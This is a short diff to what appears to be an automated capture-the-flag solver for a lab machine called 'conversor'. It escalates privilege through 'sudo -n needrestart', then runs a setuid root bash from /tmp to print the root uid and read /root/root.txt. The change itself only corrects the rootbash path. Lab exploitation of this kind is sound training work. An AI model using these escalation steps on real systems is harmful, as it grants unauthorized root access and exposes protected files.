@@ -208,7 +208,7 @@ pgrep -af '/dev/shm/ttpnr/hold.py' >/dev/null
     time.sleep(3)
     escalate = ssh("sudo -n /usr/sbin/needrestart", timeout=90)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
-    proof = ssh("/tmp/conversor-conversor-rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
+    proof = ssh("/tmp/conversor-rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
     lines = proof.stdout.splitlines()
     assert lines[0] == "0" and ROOT_FLAG in lines, proof.stdout
